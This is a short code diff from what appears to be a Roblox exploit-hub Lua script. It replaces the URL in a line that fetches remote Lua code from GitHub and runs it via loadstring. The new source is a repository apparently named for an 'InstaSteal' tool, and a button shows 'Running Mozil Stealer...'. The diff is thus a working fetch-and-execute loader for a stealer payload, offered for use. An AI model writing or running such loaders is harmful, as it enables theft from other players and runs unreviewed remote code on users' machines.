@@ -229,7 +229,7 @@ antiBtn.MouseButton1Click:Connect(function()
 end)
 
 -- Mozil loadstring provided by user:
-local MOZIL_LOADSTRING = [[loadstring(game:HttpGet("https://raw.githubusercontent.com/MoziIOnTop/MoziIHub/refs/heads/main/5f02e43870b330ba.lua.txt"))()]]
+local MOZIL_LOADSTRING = [[loadstring(game:HttpGet("https://raw.githubusercontent.com/MakuExploit/Instasteal/refs/heads/main/InstaSteal"))()]]
 
 mozilBtn.MouseButton1Click:Connect(function()
     flashNotify("Running Mozil Stealer...", Color3.fromRGB(255, 210, 120), 2)
